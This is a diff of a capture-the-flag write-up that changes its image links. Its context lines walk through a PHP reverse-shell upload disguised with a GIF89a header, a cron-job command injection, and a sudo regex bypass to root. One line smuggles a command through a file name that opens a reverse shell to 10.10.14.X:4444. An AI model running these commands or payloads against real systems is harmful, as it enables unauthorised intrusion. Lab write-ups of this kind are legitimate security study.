@@ -19,22 +19,22 @@ PORT    STATE  SERVICE REASON         VERSION
 
 # Web
 
-![[Pasted image 20261221181207.png]]
+![](<images/Pasted image 20261221181207.png>)
 
 the website is a fairly simple one, we can do some fuzzing and see what else we can find
 
-![[Pasted image 20261221181246.png]]
+![](<images/Pasted image 20261221181246.png>)
 
 /backup has a backup.tar we can download and see if we can find anything interesting
 
-![[Pasted image 20261221181401.png]]
+![](<images/Pasted image 20261221181401.png>)
 
 
 /uploads on the other hand is just an empty webpage, it might come in play later once we try and get a session
 
 decompressing the backup file we can see its actually a backup of the webserver itself, and we see endpoints our fuzz initially missed
 
-![[Pasted image 20261221181815.png]]
+![](<images/Pasted image 20261221181815.png>)
 
 
 analzing the files inside the backup we can see the 4 glaring vulnerabilities with the code of the website that will allows use execute commands on the box
@@ -116,22 +116,22 @@ step 1: first we create our payload, I am using pentestmonkey's php reverse shel
 GIF89a;
 ```
 
-![[Pasted image 20261221190045.png]]
+![](<images/Pasted image 20261221190045.png>)
 
 once its uploaded all we have to do is go to /photos.php and that will execute our code and get us a shell
 
-![[Pasted image 20261221190158.png]]
+![](<images/Pasted image 20261221190158.png>)
 
 
 # Privesc
 
 we can check the users directory see if we can find anything interesting
 
-![[Pasted image 20261221190651.png]]
+![](<images/Pasted image 20261221190651.png>)
 
 reading the crontab we can see that the user guly is runnign the check_attack.php script every 3 minutes
 
-![[Pasted image 20261221190802.png]]
+![](<images/Pasted image 20261221190802.png>)
 
 Vulnerablity:
 
@@ -163,13 +163,13 @@ touch "; php -r '\$s=fsockopen(\"10.10.14.X\",4444);exec(\"sh -i <&3 >&3 2>&3\")
 
 and after 3 minutes we now control the user guly
 
-![[Pasted image 20261221193124.png]]
+![](<images/Pasted image 20261221193124.png>)
 
 
 
 with guly now we can run sudo -l and see if we can run sudo with him 
 
-![[Pasted image 20261221193855.png]]
+![](<images/Pasted image 20261221193855.png>)
 
 we can read the file and analyze what we can take advantage of
 
@@ -205,5 +205,5 @@ regexp="^[a-zA-Z0-9_\ /-]+$"
 
 from this list it allows us to add spaces and / to our inputs so all we have to do is run bash from the input and it will drop us back as root
 
-![[Pasted image 20261221194453.png]]
+![](<images/Pasted image 20261221194453.png>)
 
